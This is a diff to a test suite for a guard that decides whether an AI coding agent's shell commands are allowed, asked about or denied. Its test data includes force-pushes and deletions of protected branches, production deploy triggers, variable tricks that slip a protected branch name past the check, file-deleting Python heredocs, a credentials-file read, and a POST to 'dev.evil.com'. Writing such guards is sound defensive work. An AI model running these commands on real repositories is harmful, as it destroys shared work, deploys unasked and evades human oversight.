@@ -145,11 +145,18 @@ test('guard: every way round a push to the release branch is caught', () => {
 
 test('guard: force, delete, mirror, tags — however the flag is written', () => {
   for (const c of ['git push -f origin ABC-12-x', 'git push -fu origin ABC-12-x', 'git push -uf origin ABC-12-x', 'git push --force origin ABC-12-x',
-    'git push --force-w origin ABC-12-x', 'git push --force-with-lease=ABC-12-x origin ABC-12-x', 'git push --forc origin ABC-12-x',
-    'git push --delet origin ABC-12-x', 'git push -d origin ABC-12-x', 'git push --mirror', 'git push --all origin', 'git push --tags',
-    'git push --prune origin', 'git push origin +ABC-12-x', 'git push origin :ABC-12-x']) {
+    'git push --force-w origin ABC-12-x', 'git push --forc origin ABC-12-x', 'git push --delet origin ABC-12-x', 'git push --mirror', 'git push --all origin', 'git push --tags',
+    'git push --prune origin', 'git push origin +ABC-12-x', 'git push -d origin main', 'git push origin :main', 'git push origin :develop', 'git push -d origin staging',
+    'git push -d origin ABC-99-x-staging', 'git push -d origin', 'git push --force-with-lease origin main', 'git push --force-with-lease origin ABC-99-x']) {
     assert.equal(verdict(bash(c)), 'deny', c);
   }
+  // after a rebase: the ticket's own branch, with a lease
+  for (const c of ['git push --force-with-lease origin ABC-12-x', 'git push --force-with-lease=refs/heads/ABC-12-x:54ec15ec origin ABC-12-x',
+    'git -C D:/repo/wt push --force-with-lease=ABC-12-x origin HEAD:refs/heads/ABC-12-x',
+    'git push -d origin ABC-12-x-staging', 'git push origin :ABC-12-x-develop']) assert.equal(verdict(bash(c)), null, c);
+  for (const c of ['git push -d origin ABC-12-x', 'git push origin :ABC-12-x', 'git push --force-with-lease origin develop', 'git push --force-with-lease origin staging']) assert.equal(verdict(bash(c)), 'ask', c);
+  assert.match(run(bash('git push -f origin ABC-12-x')).reason, /use --force-with-lease, then run it again/);
+  assert.equal(verdict(bash('git push --force-with-lease origin ABC-12-x'), ticket({ round: { n: 1 } })), 'ask', 'a round');
 });
 
 test('guard: the ticket\'s branches only — ABC-12 is not ABC-123', () => {
@@ -162,10 +169,9 @@ test('guard: the ticket\'s branches only — ABC-12 is not ABC-123', () => {
   assert.equal(verdict(bash('git push origin ABC-12-fix-develop')), null);
   assert.equal(verdict(bash('git push origin feature/x')), null, 'a branch of its PRs');
   assert.equal(verdict(bash('git push origin ABC-20-y')), null, 'a related ticket');
-  assert.equal(verdict(bash('git push origin staging')), 'deny', 'stgMerge not ticked');
-  assert.equal(verdict(bash('git push origin staging'), ticket({ do: AUTO_PRESETS.stg })), null);
+  assert.equal(verdict(bash('git push origin staging')), null, 'the STG branch is free');
   assert.equal(verdict(bash('git push origin develop')), null);
-  assert.equal(verdict(bash('git push origin develop'), ticket({ do: [] })), 'ask');
+  assert.equal(verdict(bash('git push origin develop'), ticket({ do: [] })), null);
   assert.equal(verdict(bash('git push origin ABC-12-fix'), null), 'deny', 'not an Auto ticket');
 });
 
@@ -176,8 +182,10 @@ test('guard: implicit destinations are looked up, unreadable ones asked about', 
   assert.equal(verdict(bash('git push origin HEAD'), ticket(), MON_10, { git: (d, a) => ({ ok: true, out: a.includes('@{push}') ? '' : 'main' }) }), 'deny');
   assert.equal(verdict(bash('git push'), ticket(), MON_10, { git: () => ({ ok: false, out: '' }) }), 'ask');
   assert.equal(verdict(bash('git push origin HEAD'), ticket(), MON_10, { git: () => ({ ok: true, out: 'HEAD' }) }), 'ask', 'detached');
-  assert.equal(verdict(bash('git push origin $BRANCH')), 'ask');
-  assert.equal(verdict(bash('git push origin $(echo main)')), 'ask');
+  // unreadable: refused with how to write it, so nobody is asked
+  assert.equal(verdict(bash('git push origin $BRANCH')), 'deny');
+  assert.match(run(bash('git push origin $BRANCH')).reason, /write the branch name itself/);
+  assert.equal(verdict(bash('git push origin $(echo main)')), 'deny');
   assert.equal(verdict(bash('xargs git push origin < b.txt')), 'ask');
   assert.equal(verdict(bash('$GIT push origin x')), 'ask');
   assert.equal(verdict(bash('git p origin main')), 'ask', 'an alias');
@@ -201,16 +209,15 @@ test('guard: gh — deploys, merges by their base, the API', () => {
   assert.equal(verdict(bash('gh workflow run "PROD-CD"')), 'deny');
   assert.equal(verdict(bash('gh --repo o/r workflow run PROD-CD')), 'deny');
   assert.equal(verdict(bash('gh -R o/r workflow run PROD-CD --ref main')), 'deny');
-  assert.equal(verdict(bash('gh workflow run STG-CD')), 'deny');
-  assert.equal(verdict(bash('gh workflow run STG-CD'), ticket({ do: AUTO_PRESETS.stg })), null);
+  assert.equal(verdict(bash('gh workflow run STG-CD')), null);
   assert.equal(verdict(bash('gh workflow run Other')), 'ask');
   assert.equal(verdict(bash('gh workflow disable DEV-CD')), 'deny');
   assert.equal(verdict(bash('gh run rerun 123')), 'ask');
   assert.equal(verdict(bash('gh run delete 123')), 'deny');
   assert.equal(verdict(bash('gh pr merge 12 --squash')), null, 'into develop, ticked');
-  assert.equal(verdict(bash('gh pr merge 12 --squash'), ticket({ do: [] })), 'ask');
+  assert.equal(verdict(bash('gh pr merge 12 --squash'), ticket({ do: [] })), null);
   assert.equal(verdict(bash('gh pr merge 99')), 'deny', 'into the release branch');
-  assert.equal(verdict(bash('gh pr merge 77')), 'deny', 'into staging, not ticked');
+  assert.equal(verdict(bash('gh pr merge 77')), null, 'into staging');
   assert.equal(verdict(bash('gh pr merge 12'), ticket(), MON_10, { gh: () => ({ ok: false, out: '' }) }), 'ask');
   assert.equal(verdict(bash('gh pr merge 12 --admin')), 'deny');
   assert.equal(verdict(bash('gh pr ready 12')), 'ask');
@@ -241,6 +248,48 @@ test('guard: gh — deploys, merges by their base, the API', () => {
   assert.equal(verdict(bash('gh repo view o/r')), null);
   assert.equal(verdict(bash('gh pr list --author @me')), null);
   assert.equal(verdict(bash('gh pr view 12 --json state')), null);
+});
+
+test('guard: a variable set once in the line is read; any other is not', () => {
+  for (const c of ['R=o/r; gh pr merge 12 --repo $R --merge', 'B=ABC-12-x; git push origin $B', 'B=ABC-12-x\ngit push origin "HEAD:refs/heads/$B-staging"',
+    'R=o/r; gh api repos/$R/pulls/1 --jq .draft', 'S=$(git rev-parse HEAD); gh api "repos/o/r/commits/$S/status"', 'W=STG-CD; gh workflow run $W']) assert.equal(verdict(bash(c)), null, c);
+  for (const c of ['B=main; git push origin $B', 'B=main; [ x ] && B=ABC-12-x; git push origin $B', 'B=ABC-12-x; for B in main; do git push origin $B; done',
+    'B=ABC-12-x; read B < f; git push origin $B', 'B=ABC-12-x; printf -v B main; git push origin $B', 'B=ABC-12-x git push origin $B',
+    'B=ABC-12-x; IFS= read -r B; git push origin $B', 'B=ABC-12-x; B+=y; git push origin $B', 'false && B=ABC-12-x; b=main; git push origin $B',
+    'B="ABC-12-x main"; git push origin $B', 'W=PROD-CD; gh workflow run $W', 'gh workflow run $W', 'N=12; gh pr merge $N',
+    'S=$(cat f); gh api repos/o/r/commits/$S', 'S=x; gh api -X POST "repos/o/r/$T"']) assert.equal(verdict(bash(c)), 'deny', c);
+  // left empty, the push goes where the checked-out branch goes
+  assert.equal(verdict(bash('false && B=ABC-12-x; git push origin $B'), ticket(), MON_10, { git: () => ({ ok: true, out: 'origin/main' }) }), 'deny');
+  assert.equal(verdict(bash('gh pr merge 12 --merge --match-head-commit "$(git rev-parse ABC-12-x)"')), null);
+});
+
+test('guard: loops, waits and tests around everyday commands', () => {
+  for (const c of ['for i in $(seq 1 9); do v=$(curl -s https://dev.example.org/i | awk \'{printf "%d",$2}\'); [ -n "$v" ] && exit 0; sleep 5; done',
+    'if [ "$(gh run list --workflow dev.yml --json status -q \'length\')" != 0 ]; then echo busy; fi', 'git show a | git patch-id --stable',
+    'curl -s -D - -X OPTIONS -H "Origin: https://a.example.org" https://dev.example.org/x', 'python -I - "$now" <<\'E\'\nprint(1)\nE']) assert.equal(verdict(bash(c)), null, c);
+  assert.equal(verdict(bash('while true; do x=1 git push origin main; done')), 'deny');
+  assert.equal(verdict(bash('python -I - "$now" <<\'E\'\nimport os\nos.system("git push origin main")\nE')), 'ask', '-I takes no value: the code is read');
+  // sending to DEV / STG of an allowed domain
+  const c2 = { ...cfg, domains: [...cfg.domains, 'example.org'] };
+  const d = (c) => { const r = decide(bash(c), { ticket: ticket(), cfg: c2, now: MON_10, cwd: 'D:/repo', git, gh }); return r ? r.decision : null; };
+  assert.equal(d('curl -X POST -d {} https://dev-api.example.org/x'), null);
+  assert.equal(d('curl -X POST -d {} https://stg.example.org/x'), null);
+  assert.equal(d('curl -X POST -d {} https://api.example.org/x'), 'ask', 'maybe the real one');
+  assert.equal(d('curl -X POST -d {} https://dev.evil.com/x'), 'deny');
+});
+
+test('guard: inline python that only reads may read what is append-only or a transcript', () => {
+  const py = (code, o = '-I -', f = '~/.claude/csm-review-log.jsonl') => verdict(bash(`python ${o} "${f}" <<'E'\n${code}\nE`));
+  const read = "import json,sys,os\nfor l in open(sys.argv[1],encoding='utf-8'): print(json.loads(l), os.path.exists(sys.argv[1]))";
+  assert.equal(py(read), null);
+  assert.equal(py(read, '-X utf8 -I -'), null);
+  assert.equal(py(read, '-I -', '~/.claude/projects/D--repo/0b63169b/tool-results/x.txt'), null);
+  assert.notEqual(py(read, '-I -', '~/.claude/.credentials.json'), null, 'secrets stay closed');
+  assert.notEqual(py(read, 'x.py -'), null, 'a script runs, not the heredoc');
+  for (const code of ["open(sys.argv[1],'w')", "import sys\nopen(sys.argv[1],mode='a').close()", "import sys\no=open\no(sys.argv[1],'w')", 'import sys,os\nos.remove(sys.argv[1])',
+    'import sys,os as q\nq.remove(sys.argv[1])', 'from os import remove\nremove(1)', 'import shutil,sys\nshutil.move(sys.argv[1],"x")', "import sys\nopen(sys.argv[1],m)",
+    "import sys\nopen(*[sys.argv[1],'w'])", 'from pathlib import Path\nPath("x").unlink()', "import sys\nx=os\nx.remove(1)", "import sys\nopen(sys.argv[1],'r+')",
+    "import sys\nsys.modules['os'].remove(1)", "import json,sys\njson.codecs.open(sys.argv[1],'w')"]) assert.notEqual(py(code), null, code);
 });
 
 test('guard: links, @mentions, raw HTTP sends', () => {
